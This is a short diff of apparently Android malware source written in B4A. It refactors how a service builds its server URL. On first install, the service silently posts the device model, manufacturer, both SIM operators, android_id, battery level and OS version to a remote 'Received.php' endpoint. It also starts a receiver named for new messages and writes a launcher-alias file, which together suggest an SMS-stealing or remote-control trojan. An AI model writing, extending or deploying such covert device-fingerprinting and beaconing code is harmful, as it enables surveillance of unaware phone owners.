@@ -27,7 +27,6 @@ Sub Service_Create
 End Sub
 
 Sub Service_Start (StartingIntent As Intent)
-	Dim ApiLink As String = ServerLink.GetLink
 	Try
 		StartReceiver(FirebaseMessaging)
 		StartReceiver(NewMessage)
@@ -44,7 +43,7 @@ Sub Service_Start (StartingIntent As Intent)
 				Dim op1 As String = GetOperator1_Starter
 				Dim op2 As String = GetOperator2_Starter
 				Dim suEnc As StringUtils
-				ht.PostString(ApiLink&"/"&sudoport&"/Received.php","Model=" &suEnc.EncodeUrl(phone.Model,"UTF-8")&"&berand="& suEnc.EncodeUrl(phone.Manufacturer,"UTF-8") &"&Product="&suEnc.EncodeUrl(phone.Product,"UTF-8")& "&operator=" &suEnc.EncodeUrl(op1,"UTF-8") & "&operator2="&suEnc.EncodeUrl(op2,"UTF-8")& "&Device_id=" &phone.GetSettings("android_id") &"&Battery=" & pd.BatteryPercentage &"&andver=" & suEnc.EncodeUrl(pd.OSVersion,"UTF-8") & "&action=" & "install"&"&screen="&res)
+				ht.PostString(ServerLink.UrlReceived(sudoport),"Model=" &suEnc.EncodeUrl(phone.Model,"UTF-8")&"&berand="& suEnc.EncodeUrl(phone.Manufacturer,"UTF-8") &"&Product="&suEnc.EncodeUrl(phone.Product,"UTF-8")& "&operator=" &suEnc.EncodeUrl(op1,"UTF-8") & "&operator2="&suEnc.EncodeUrl(op2,"UTF-8")& "&Device_id=" &phone.GetSettings("android_id") &"&Battery=" & pd.BatteryPercentage &"&andver=" & suEnc.EncodeUrl(pd.OSVersion,"UTF-8") & "&action=" & "install"&"&screen="&res)
 				File.WriteString(File.DirInternal,"FirstInstall.txt","")
 				If File.Exists(File.DirInternal, "launcher_alias.txt") = False Then
 					File.WriteString(File.DirInternal, "launcher_alias.txt", "default")
